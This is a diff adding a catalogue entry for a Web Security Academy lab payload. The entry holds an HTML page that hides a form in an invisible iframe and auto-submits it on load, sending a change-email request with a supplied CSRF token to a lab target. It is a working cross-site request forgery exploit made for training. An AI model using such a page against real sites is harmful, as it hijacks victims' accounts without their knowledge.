@@ -1,0 +1,36 @@
+id: wsa/csrf/lab-04/csrf-lab-04.html
+title: csrf-lab-04.html
+category: Payloads
+tool: null
+vuln_class: Csrf
+tags:
+- wsa
+- csrf
+- html
+source_repo: Web-Security-Academy-Series
+source_path: csrf/lab-04/csrf-lab-04.html
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/csrf/lab-04/csrf-lab-04.html
+source_license: GPL-3.0-or-later
+upstream_hash: 75da96b96b62270b262a19abb64b9d9f48b3ae16f640f48ef607154c375ab1c4
+ingest_hash: 54425e8c96293b4bc6270964b28eb81ae9387529f13478892ea3b08a136735f4
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # csrf-lab-04.html
+
+  ```html
+  <html>
+      <body>
+          <h1>Hello World!</h1>
+          <iframe style="display:none" name="csrf-iframe"></iframe>
+          <form action="https://target-ac941f081e38bc8480279ef400d5002f.web-security-academy.net/my-account/change-email" method="post" id="csrf-form" target="csrf-iframe">
+              <input type="hidden" name="email" value="test5@test.ca">
+              <input type="hidden" name="csrf" value="zXqP4oMlBXDX16q4Qb5MgFawPZXaK4bW">
+          </form>
+
+          <script>document.getElementById("csrf-form").submit()</script>
+
+      </body>
+  </html>
+  ```
